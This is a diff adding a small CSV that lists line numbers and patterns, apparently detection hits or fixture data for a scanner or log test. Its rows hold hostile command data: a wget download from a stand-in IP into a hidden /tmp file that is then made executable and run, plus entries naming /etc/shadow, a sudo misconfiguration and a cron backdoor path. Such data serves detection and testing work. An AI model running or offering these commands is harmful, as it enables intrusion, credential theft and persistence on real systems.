@@ -1,0 +1,10 @@
+line,pattern,offset
+11259,cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin,0
+11260,cmd=chmod +x /tmp/.cache.bin,0
+11261,cmd=/tmp/.cache.bin,0
+46066,path=/etc/shadow,0
+46067,target=root method=sudo-misconfig,0
+46068,path=/etc/cron.d/backdoor,0
+62927,cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin,0
+62928,cmd=chmod +x /tmp/.cache.bin,0
+62929,cmd=/tmp/.cache.bin,0
